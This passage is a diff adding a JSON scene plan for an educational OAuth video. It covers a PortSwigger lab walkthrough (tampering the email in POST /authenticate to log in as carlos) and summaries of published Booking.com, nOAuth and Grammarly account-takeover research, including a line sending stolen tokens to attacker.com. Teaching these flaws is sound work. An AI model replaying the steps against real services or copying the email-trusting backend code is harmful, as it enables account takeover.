@@ -1,0 +1,2901 @@
+{
+ "script": "../portswigger-series/scripts/oauth/script.md",
+ "captions": "captions.srt",
+ "series": "OAUTH EXPLAINED",
+ "version": 3,
+ "dance_blocks": [
+  3,
+  15
+ ],
+ "standard": "Real-world material mandate: every named disclosure/product/lab is a researched facsimile (real masthead, headline, date, quoted passage); metaphors only for abstract mechanisms; the Dance is connective tissue only (build + recap); stage text = VISUAL material or recorded plan_sources.",
+ "blocks": [
+  {
+   "part": 1,
+   "zone": "FULL",
+   "name": "Cold open: signing in as Carlos with your own OAuth token",
+   "metaphor": "The real lab card and blog login sit above the four captured messages: the authorization request, the 302 with the token in the fragment, the intercepted POST /authenticate body (email edited, token boxed) and the session page that opens as carlos.",
+   "visual_identity": "lab card / login browser / auth request / 302 / authenticate body / session",
+   "elements": [
+    {
+     "id": "lab",
+     "type": "ArticleCard",
+     "slot": "e00",
+     "data": {
+      "source": "PortSwigger",
+      "date": "APPRENTICE",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: Authentication bypass via OAuth implicit flow",
+      "body": [
+       "This lab uses an OAuth service to allow users to log in with their social media account."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "portswigger lab card authentication bypass",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "apprentice difficulty",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "authentication bypass oauth implicit flow lab",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "lab uses oauth service social media account",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.34
+     ]
+    },
+    {
+     "id": "login",
+     "type": "BrowserScreen",
+     "slot": "e01",
+     "data": {
+      "url": "https://LAB-ID.web-security-academy.net/my-account",
+      "pageTitle": "My Account",
+      "page": [
+       "Log in with social media",
+       "Username   wiener"
+      ],
+      "pageTag": "wiener:peter"
+     },
+     "focus": [
+      {
+       "t": "url",
+       "when": "log in with social media blog page",
+       "act": "reveal"
+      },
+      {
+       "t": "page.0",
+       "when": "my account login page username",
+       "act": "reveal"
+      },
+      {
+       "t": "page.1",
+       "when": "sign in legitimately as wiener",
+       "act": "reveal"
+      },
+      {
+       "t": "pageTag",
+       "when": "wiener peter credentials",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.34
+     ]
+    },
+    {
+     "id": "authreq",
+     "type": "CodePanel",
+     "slot": "e02",
+     "data": {
+      "title": "GET /auth",
+      "language": "http",
+      "lines": [
+       "GET /auth?client_id=...&response_type=token",
+       "  &redirect_uri=https://LAB-ID.web-security-academy.net",
+       "  &scope=openid%20profile%20email"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get auth client id response type token",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "redirect uri https lab id web security academy net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "scope openid 20profile 20email",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.26,
+      0.55
+     ]
+    },
+    {
+     "id": "authres",
+     "type": "CodePanel",
+     "slot": "e03",
+     "data": {
+      "title": "302",
+      "language": "http",
+      "lines": [
+       "HTTP/1.1 302 Found",
+       "Location: https://LAB-ID.web-security-academy.net",
+       "  /oauth-callback#access_token=eyJ..."
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "http 1 1 302 found",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "location https lab id web security academy net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "oauth callback access token eyj",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.3,
+      0.58
+     ]
+    },
+    {
+     "id": "body",
+     "type": "CodePanel",
+     "slot": "e04",
+     "data": {
+      "title": "POST /authenticate",
+      "language": "json",
+      "lines": [
+       "{\"email\": \"wiener@normal-user.net\",",
+       "\"username\": \"wiener\",",
+       "\"token\": \"4f9c8a...\"}"
+      ],
+      "reveal": true,
+      "boxed": "email"
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "email wiener normal user net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "username wiener",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "token 4f9c8a",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.44,
+      0.8
+     ]
+    },
+    {
+     "id": "session",
+     "type": "CodePanel",
+     "slot": "e05",
+     "data": {
+      "title": "GET /my-account",
+      "language": "http",
+      "lines": [
+       "GET /my-account",
+       "200 OK",
+       "Signed in as: carlos"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get my account",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "200 ok",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "signed in as carlos",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.72,
+      1.0
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "ps-implicit",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: Authentication bypass via OAuth implicit flow",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-authentication-bypass-via-oauth-implicit-flow",
+     "evidence": [
+      "Lab: Authentication bypass via OAuth implicit flow",
+      "APPRENTICE",
+      "This lab uses an OAuth service to allow users to log in with their social media account. Flawed validation by the client application makes it possible for an attacker to log in to other users' accounts without knowing their password.",
+      "You can log in with your own social media account using the following credentials: wiener:peter",
+      "This starts from the authorization request GET /auth?client_id=[...]",
+      "It then logs the user in by sending a POST request containing this information to its own /authenticate endpoint, along with the access token.",
+      "In Repeater, change the email address to carlos@carlos-montoya.net and send the request.",
+      "Right-click on the POST request and select Request in browser In original session",
+      "ACCESS THE LAB"
+     ]
+    }
+   ]
+  },
+  {
+   "part": 1,
+   "zone": "FULL",
+   "name": "Real-world impact: Booking.com, Azure AD nOAuth, and Grammarly",
+   "metaphor": "Three disclosure columns: each real article card sits above its attack chain, so the page that reported the flaw and the message chain that exploited it are on screen together.",
+   "visual_identity": "three article facsimiles + three attack-chain panels",
+   "elements": [
+    {
+     "id": "booking",
+     "type": "ArticleCard",
+     "slot": "f00",
+     "data": {
+      "source": "Salt Labs",
+      "date": "2 March 2023",
+      "kicker": "OAUTH RESEARCH",
+      "headline": "Traveling with OAuth — Account Takeover on Booking.com",
+      "body": [
+       "I was able to chain together three different security issues, which I will explain in detail, to enable full account takeover at Booking.com.",
+       "Security gap 1 — not allowing a unique path.",
+       "Security gap 2 — open redirection."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "salt labs booking article",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "march two thousand twenty three",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "oauth research kicker",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "traveling with oauth account takeover booking",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "chain together three different security issues",
+       "act": "reveal"
+      },
+      {
+       "t": "body.1",
+       "when": "security gap one unique path",
+       "act": "reveal"
+      },
+      {
+       "t": "body.2",
+       "when": "security gap two open redirection",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.4
+     ]
+    },
+    {
+     "id": "noauth",
+     "type": "ArticleCard",
+     "slot": "f01",
+     "data": {
+      "source": "Descope",
+      "date": "20 June 2023",
+      "kicker": "COMPANY UPDATES",
+      "headline": "nOAuth: How Microsoft OAuth Misconfiguration Can Lead to Full Account Takeover",
+      "body": [
+       "the email claim is both mutable and unverified",
+       "merging user accounts results in full account takeover"
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "descope documented noauth",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "june two thousand twenty three",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "company updates",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "noauth microsoft oauth misconfiguration",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "email claim mutable and unverified azure ad",
+       "act": "reveal"
+      },
+      {
+       "t": "body.1",
+       "when": "merging user accounts full account takeover",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.38,
+      0.7
+     ]
+    },
+    {
+     "id": "grammarly",
+     "type": "ArticleCard",
+     "slot": "f02",
+     "data": {
+      "source": "Salt Labs",
+      "date": "24 October 2023",
+      "kicker": "OAUTH RESEARCH",
+      "headline": "Oh-Auth — Abusing OAuth to take over millions of accounts",
+      "body": [
+       "Hackers could take over millions of accounts on Grammarly, Vidio and Bukalapak.",
+       "The outcome of this research impacted hundreds of millions of users.",
+       "it is the responsibility of the developer to verify the access token"
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "october salt labs grammarly",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "october two thousand twenty three",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "oauth research",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "oh auth abusing oauth millions accounts",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "grammarly vidio bukalapak accounts",
+       "act": "reveal"
+      },
+      {
+       "t": "body.1",
+       "when": "hundreds of millions of users",
+       "act": "reveal"
+      },
+      {
+       "t": "body.2",
+       "when": "developer verify the access token",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.68,
+      1.0
+     ]
+    },
+    {
+     "id": "chain-booking",
+     "type": "CodePanel",
+     "slot": "f10",
+     "data": {
+      "title": "three gaps",
+      "language": "http",
+      "lines": [
+       "redirect_uri=https://account.booking.com/",
+       "  oauth2/authorize?.../settings/oauth_callback",
+       "response_type=code, token",
+       "#code=...&token=... -> attacker.com"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "redirect uri https account booking com",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "oauth2 authorize settings oauth callback",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "response type code token",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "code token attacker com",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.08,
+      0.42
+     ]
+    },
+    {
+     "id": "chain-noauth",
+     "type": "CodePanel",
+     "slot": "f11",
+     "data": {
+      "title": "nOAuth",
+      "language": "json",
+      "lines": [
+       "sub: attacker object id",
+       "email: omer@descope.com",
+       "tenant: l33th4x0r.onmicrosoft.com",
+       "merge by email -> victim session"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "sub attacker object id",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "email omer descope com",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "tenant l33th4x0r onmicrosoft com",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "merge by email victim session",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.42,
+      0.74
+     ]
+    },
+    {
+     "id": "chain-gram",
+     "type": "CodePanel",
+     "slot": "f12",
+     "data": {
+      "title": "token replay",
+      "language": "http",
+      "lines": [
+       "token minted for app 92356 (Vidio)",
+       "GET /me (Grammarly) Authorization: Bearer",
+       "200 OK -> victim profile",
+       "no audience check"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "token minted for app 92356 vidio",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "get me grammarly authorization bearer",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "200 ok victim profile",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "no audience check",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.7,
+      1.0
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "salt-booking",
+     "publisher": "Salt Labs",
+     "title": "Traveling with OAuth — Account Takeover on Booking.com",
+     "author": "Aviad Carmel",
+     "date": "2023-03-02",
+     "url": "https://salt.security/blog/traveling-with-oauth-account-takeover-on-booking-com",
+     "evidence": [
+      "Traveling with OAuth — Account Takeover on Booking.com",
+      "March 2, 2023",
+      "2 March 2023",
+      "Aviad Carmel, Security Researcher, Salt Labs",
+      "I was able to chain together three different security issues, which I will explain in detail, to enable full account takeover at Booking.com.",
+      "Security gap 1 — not allowing a unique path",
+      "Security gap 2 — open redirection",
+      "https://www.facebook.com/v3.0/dialog/oauth?redirect_uri=https://account.booking.com/&scope=email&client_id=210068525731476&state=large_object]&response_type=code",
+      "https://account.booking.com/oauth2/authorize?aid=123;client_id=d1cDdLj40ACItEtxJLTo;redirect_uri=https://account.booking.com/settings/oauth_callback;response_type=code;state=eyJteX...ifQ",
+      "By changing the response type from code to code, token. Facebook will send both the code and the token in the hash fragment.",
+      "Booking redirects the victim to: https://attacker.com/index.php",
+      "attackers could then use the compromised booking.com login to also log into sister company Kayak.com"
+     ]
+    },
+    {
+     "id": "descope-noauth",
+     "publisher": "Descope",
+     "title": "nOAuth: How Microsoft OAuth Misconfiguration Can Lead to Full Account Takeover",
+     "author": "Omer Cohen",
+     "date": "2023-06-20",
+     "url": "https://www.descope.com/blog/post/noauth",
+     "evidence": [
+      "nOAuth: How Microsoft OAuth Misconfiguration Can Lead to Full Account Takeover",
+      "Company Updates",
+      "June 20, 2023",
+      "20 June 2023",
+      "Omer Cohen, Chief Security Officer",
+      "According to the OAuth specification, the user is uniquely identified by the sub (subject) claim.",
+      "In Microsoft Azure AD, the email claim is both mutable and unverified so it should never be trusted or used as an identifier.",
+      "A bad actor can change the Email attribute under Contact Information in the Azure AD account to control the email claim in the returned identity JWT.",
+      "Victim's email address: omer@descope[.]com",
+      "Attacker's email address: badguy@l33th4x0r.onmicrosoft.com",
+      "in the case of nOAuth, as the email address is not trusted or verified, merging user accounts results in full account takeover by the attacker",
+      "nOAuth is an authentication implementation flaw that can affect Microsoft Azure AD multi-tenant OAuth applications."
+     ]
+    },
+    {
+     "id": "msrc-nosauth",
+     "publisher": "Microsoft Security Response Center",
+     "title": "Potential Risk of Privilege Escalation in Azure AD Applications",
+     "author": "MSRC",
+     "date": "2023-06-20",
+     "url": "https://www.microsoft.com/en-us/msrc/blog/2023/06/potential-risk-of-privilege-escalation-in-azure-ad-applications",
+     "evidence": [
+      "Potential Risk of Privilege Escalation in Azure AD Applications",
+      "June 20, 2023",
+      "Microsoft recommends never using the email claim for authorization purposes.",
+      "An attacker can falsify the email claim in tokens issued to applications.",
+      "use of the email claim from access tokens for authorization can lead to an escalation of privilege"
+     ]
+    },
+    {
+     "id": "salt-ohauth",
+     "publisher": "Salt Labs",
+     "title": "Oh-Auth — Abusing OAuth to take over millions of accounts",
+     "author": "Aviad Carmel",
+     "date": "2023-10-24",
+     "url": "https://salt.security/blog/oh-auth-abusing-oauth-to-take-over-millions-of-accounts",
+     "evidence": [
+      "Oh-Auth — Abusing OAuth to take over millions of accounts",
+      "October 24, 2023",
+      "24 October 2023",
+      "Hackers could take over millions of accounts on Grammarly, Vidio and Bukalapak.",
+      "The outcome of this research impacted hundreds of millions of users",
+      "Vidio is an online video streaming platform with 100M monthly active users.",
+      "In the case of Vidio, the App ID is 92356.",
+      "it is the responsibility of the developer to verify the access token",
+      "Instead of calling the token secret123 I called it token_of_Dan_for_Vidio.com(92356)"
+     ]
+    }
+   ]
+  },
+  {
+   "part": 1,
+   "zone": "L/R SPLIT",
+   "name": "Building The OAuth Dance and the hotel valet key",
+   "metaphor": "The Dance is assembled once, left to right, on a top rail; below it a valet keyring lays out a limited key beside a blocked key, and the calendar app's scoped request is pinned as a receipt.",
+   "visual_identity": "assembly rail / valet keyring / scoped API receipt",
+   "elements": [
+    {
+     "id": "dance",
+     "type": "DanceBand",
+     "slot": "rail",
+     "data": {
+      "title": "The OAuth Dance",
+      "nodes": [
+       "User",
+       "Client app",
+       "OAuth provider",
+       "Consent",
+       "Token",
+       "Client uses token"
+      ],
+      "flaws": [],
+      "ordered": true
+     },
+     "focus": [
+      {
+       "t": "node.0",
+       "when": "user begins",
+       "act": "build"
+      },
+      {
+       "t": "node.1",
+       "when": "client app",
+       "act": "build"
+      },
+      {
+       "t": "node.2",
+       "when": "oauth provider bounce",
+       "act": "build"
+      },
+      {
+       "t": "node.3",
+       "when": "consent approve",
+       "act": "build"
+      },
+      {
+       "t": "node.4",
+       "when": "token issue limited",
+       "act": "build"
+      },
+      {
+       "t": "node.5",
+       "when": "client uses token read approved",
+       "act": "build"
+      }
+     ]
+    },
+    {
+     "id": "valet",
+     "type": "MetaphorScene",
+     "slot": "leftbottom",
+     "data": {
+      "layout": "keyring",
+      "actors": [
+       {
+        "id": "key",
+        "kind": "key",
+        "x": -150,
+        "y": -40,
+        "w": 400,
+        "h": 150,
+        "label": "Hotel Valet Key",
+        "sub": "Ignition + Front Seat",
+        "tone": "mint"
+       },
+       {
+        "id": "ring",
+        "kind": "tag",
+        "x": 170,
+        "y": -110,
+        "w": 240,
+        "h": 52,
+        "label": "master house keyring",
+        "tone": "muted"
+       },
+       {
+        "id": "blocked",
+        "kind": "lock",
+        "x": 170,
+        "y": 30,
+        "w": 240,
+        "h": 100,
+        "label": "Glovebox + Trunk",
+        "tone": "coral"
+       }
+      ],
+      "links": [
+       {
+        "from": "key",
+        "to": "blocked",
+        "tone": "muted",
+        "dashed": true
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "actor.key",
+       "when": "hotel valet key ignition front seat unlocks",
+       "act": "slide"
+      },
+      {
+       "t": "actor.blocked",
+       "when": "glovebox trunk blocks master keyring",
+       "act": "snap"
+      },
+      {
+       "t": "actor.ring",
+       "when": "master house keyring instead password",
+       "act": "pulse"
+      }
+     ]
+    },
+    {
+     "id": "request",
+     "type": "CodePanel",
+     "slot": "rightbottom",
+     "data": {
+      "title": "GET /api/contacts",
+      "language": "",
+      "lines": [
+       "scope=contacts.readonly",
+       "Authorization: Bearer ***"
+      ],
+      "boxed": "Authorization"
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "scope contacts readonly",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "authorization bearer",
+       "act": "reveal"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 1,
+   "zone": "LOWER THIRD",
+   "name": "Authorization versus authentication confusion",
+   "metaphor": "An identity-card slot rejects the valet key: the access token slides in and jams, red; a signed OIDC identity card fits and clicks green, while the root-flaw plate locks along the bottom.",
+   "visual_identity": "badge reader / key that will not fit / signed ID card",
+   "elements": [
+    {
+     "id": "reader",
+     "type": "MetaphorScene",
+     "slot": "full",
+     "data": {
+      "layout": "slot",
+      "actors": [
+       {
+        "id": "dance",
+        "kind": "tag",
+        "x": 0,
+        "y": -278,
+        "w": 340,
+        "h": 44,
+        "label": "The OAuth Dance",
+        "tone": "muted"
+       },
+       {
+        "id": "key",
+        "kind": "token",
+        "x": -420,
+        "y": 40,
+        "w": 300,
+        "h": 110,
+        "label": "Access Token",
+        "sub": "opaque string: \"what may be accessed\"",
+        "tone": "amber"
+       },
+       {
+        "id": "slot",
+        "kind": "gate",
+        "x": 0,
+        "y": -30,
+        "w": 420,
+        "h": 280,
+        "label": "Identity Card",
+        "sub": "\"who is at the keyboard\"",
+        "tone": "coral"
+       },
+       {
+        "id": "id",
+        "kind": "badge",
+        "x": 420,
+        "y": 40,
+        "w": 360,
+        "h": 160,
+        "label": "OpenID Connect (OIDC) Signed ID Token",
+        "sub": "ID Token",
+        "tone": "mint"
+       },
+       {
+        "id": "flaw",
+        "kind": "banner",
+        "x": 0,
+        "y": 205,
+        "w": 1520,
+        "h": 60,
+        "label": "Root flaw: treating a delegated permission ticket as proof of user identity",
+        "tone": "coral"
+       }
+      ],
+      "links": [
+       {
+        "from": "key",
+        "to": "slot",
+        "tone": "coral",
+        "label": "Token -> Client uses token"
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "actor.key",
+       "when": "authorization access token opaque what accessed unlock",
+       "act": "slide"
+      },
+      {
+       "t": "actor.slot",
+       "when": "authentication proves identity badge slot fails fit",
+       "act": "reject"
+      },
+      {
+       "t": "actor.id",
+       "when": "openid connect oidc signed id token identity",
+       "act": "snap"
+      },
+      {
+       "t": "actor.flaw",
+       "when": "root flaw permission ticket identity log in",
+       "act": "stamp"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 2,
+   "zone": "L/R SPLIT",
+   "name": "Implicit flow versus Authorization Code + PKCE",
+   "metaphor": "Two delivery lanes: on the left a live access token rides an open glass conveyor through the browser's URL fragment; on the right a coat-check counter trades a one-time ticket for a secret PIN behind a private server door.",
+   "visual_identity": "glass conveyor vs coat-check counter",
+   "elements": [
+    {
+     "id": "lanes",
+     "type": "MetaphorScene",
+     "slot": "full",
+     "data": {
+      "layout": "lanes",
+      "actors": [
+       {
+        "id": "implicit",
+        "kind": "browser",
+        "x": -430,
+        "y": -120,
+        "w": 720,
+        "h": 240,
+        "url": "/callback#access_token=ey...",
+        "title": "Implicit Flow: response_type=token",
+        "lines": [
+         "access_token",
+         "location.hash",
+         "page JavaScript"
+        ]
+       },
+       {
+        "id": "provider",
+        "kind": "tag",
+        "x": -430,
+        "y": -272,
+        "w": 300,
+        "h": 44,
+        "label": "OAuth provider",
+        "tone": "muted"
+       },
+       {
+        "id": "live",
+        "kind": "token",
+        "x": -430,
+        "y": 55,
+        "w": 300,
+        "h": 90,
+        "label": "access_token",
+        "sub": "#access_token=ey...",
+        "tone": "amber"
+       },
+       {
+        "id": "frag",
+        "kind": "tag",
+        "x": -430,
+        "y": 165,
+        "w": 380,
+        "h": 50,
+        "label": "browser URL fragment",
+        "tone": "coral"
+       },
+       {
+        "id": "pkce",
+        "kind": "card",
+        "x": 400,
+        "y": -120,
+        "w": 560,
+        "h": 220,
+        "title": "Authorization Code + PKCE",
+        "lines": [
+         "response_type=code",
+         "code_challenge = SHA256(code_verifier)"
+        ],
+        "tone": "mint"
+       },
+       {
+        "id": "ticket",
+        "kind": "token",
+        "x": 0,
+        "y": 70,
+        "w": 240,
+        "h": 80,
+        "label": "?code=8b2f",
+        "sub": "claim ticket",
+        "tone": "mint"
+       },
+       {
+        "id": "door",
+        "kind": "gate",
+        "x": 380,
+        "y": 130,
+        "w": 300,
+        "h": 150,
+        "label": "POST /token",
+        "sub": "server-to-server",
+        "tone": "mint"
+       },
+       {
+        "id": "server",
+        "kind": "card",
+        "x": 700,
+        "y": 80,
+        "w": 220,
+        "h": 180,
+        "title": "server-to-server",
+        "lines": [
+         "code + client_secret",
+         "+ code_verifier"
+        ],
+        "tone": "mint"
+       }
+      ],
+      "links": [
+       {
+        "from": "ticket",
+        "to": "door",
+        "tone": "mint"
+       },
+       {
+        "from": "door",
+        "to": "server",
+        "tone": "mint"
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "actor.implicit",
+       "when": "implicit flow response type token browser fragment",
+       "act": "pulse"
+      },
+      {
+       "t": "actor.live",
+       "when": "live access token url fragment javascript reads",
+       "act": "travel"
+      },
+      {
+       "t": "actor.frag",
+       "when": "hash symbol scripts redirects fragment leak",
+       "act": "pulse"
+      },
+      {
+       "t": "actor.pkce",
+       "when": "authorization code pkce challenge sha256 verifier",
+       "act": "slide"
+      },
+      {
+       "t": "actor.ticket",
+       "when": "browser carries one-time code ticket 8b2f",
+       "act": "travel"
+      },
+      {
+       "t": "actor.door",
+       "when": "server trades private back channel post token",
+       "act": "open"
+      },
+      {
+       "t": "actor.server",
+       "when": "client secret code verifier exchange server",
+       "act": "stamp"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 2,
+   "zone": "L/R SPLIT",
+   "name": "Walkthrough: Authentication bypass via OAuth implicit flow",
+   "metaphor": "The lab card anchors the walkthrough; the proxy history, the authorization request, the Repeater body, the 302 and the backend check are all staged at once, each beat lifting one more line.",
+   "visual_identity": "lab card / proxy rows / auth request / repeater body / 302 / backend",
+   "elements": [
+    {
+     "id": "lab",
+     "type": "ArticleCard",
+     "slot": "e00",
+     "data": {
+      "source": "PortSwigger",
+      "date": "APPRENTICE",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: Authentication bypass via OAuth implicit flow",
+      "body": [
+       "You can log in with your own social media account using the following credentials: wiener:peter"
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "portswigger lab walkthrough",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "apprentice difficulty",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "authentication bypass implicit flow lab",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "step one open my account",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.24
+     ]
+    },
+    {
+     "id": "proxy",
+     "type": "StatusTable",
+     "slot": "e01",
+     "data": {
+      "caption": "proxy · HTTP history",
+      "rows": [
+       {
+        "method": "GET",
+        "path": "/auth?client_id=...",
+        "status": "302",
+        "note": "#access_token in fragment"
+       },
+       {
+        "method": "GET",
+        "path": "/me",
+        "status": "200",
+        "note": "provider userinfo"
+       },
+       {
+        "method": "POST",
+        "path": "/authenticate",
+        "status": "302",
+        "note": "JSON body"
+       },
+       {
+        "method": "GET",
+        "path": "/my-account",
+        "status": "200",
+        "note": "session cookie"
+       }
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "title",
+       "when": "burp proxy http history",
+       "act": "reveal"
+      },
+      {
+       "t": "caption",
+       "when": "step two inspect proxy",
+       "act": "reveal"
+      },
+      {
+       "t": "row.0",
+       "when": "get auth response type token",
+       "act": "reveal"
+      },
+      {
+       "t": "row.1",
+       "when": "callback calls slash me",
+       "act": "reveal"
+      },
+      {
+       "t": "row.2",
+       "when": "post slash authenticate backend",
+       "act": "reveal"
+      },
+      {
+       "t": "row.3",
+       "when": "my account session cookie",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.08,
+      0.42
+     ]
+    },
+    {
+     "id": "authreq",
+     "type": "CodePanel",
+     "slot": "e02",
+     "data": {
+      "title": "GET /auth",
+      "language": "http",
+      "lines": [
+       "GET /auth?client_id=...&response_type=token",
+       "  &redirect_uri=https://LAB-ID.web-security-academy.net",
+       "  &scope=openid%20profile%20email"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get auth client id response type token",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "redirect uri https lab id web security academy net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "scope openid 20profile 20email",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.12,
+      0.42
+     ]
+    },
+    {
+     "id": "tamper",
+     "type": "CodePanel",
+     "slot": "e03",
+     "data": {
+      "title": "POST /authenticate · Repeater",
+      "language": "json",
+      "lines": [
+       "{\"email\": \"carlos@carlos-montoya.net\",",
+       "\"username\": \"wiener\",",
+       "\"token\": \"4f9c8a...\"}"
+      ],
+      "reveal": true,
+      "boxed": "email"
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "email carlos carlos montoya net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "username wiener",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "token 4f9c8a",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.4,
+      0.74
+     ]
+    },
+    {
+     "id": "cookie",
+     "type": "CodePanel",
+     "slot": "e04",
+     "data": {
+      "title": "302 Found",
+      "language": "http",
+      "lines": [
+       "HTTP/1.1 302 Found",
+       "Set-Cookie: ***",
+       "Signed in as: carlos"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "http 1 1 302 found",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "set cookie",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "signed in as carlos",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.62,
+      0.92
+     ]
+    },
+    {
+     "id": "backend",
+     "type": "CodePanel",
+     "slot": "e05",
+     "data": {
+      "title": "backend",
+      "language": "js",
+      "lines": [
+       "provider.validToken(req.body.token)",
+       "  -> true",
+       "createSession(req.body.email)"
+      ],
+      "reveal": true,
+      "footer": "LAB SOLVED"
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "provider validtoken req body token",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "true",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "createsession req body email",
+       "act": "reveal"
+      },
+      {
+       "t": "footer",
+       "when": "lab solved",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.7,
+      1.0
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "ps-implicit",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: Authentication bypass via OAuth implicit flow",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-authentication-bypass-via-oauth-implicit-flow",
+     "evidence": [
+      "Lab: Authentication bypass via OAuth implicit flow",
+      "APPRENTICE",
+      "This lab uses an OAuth service to allow users to log in with their social media account. Flawed validation by the client application makes it possible for an attacker to log in to other users' accounts without knowing their password.",
+      "You can log in with your own social media account using the following credentials: wiener:peter",
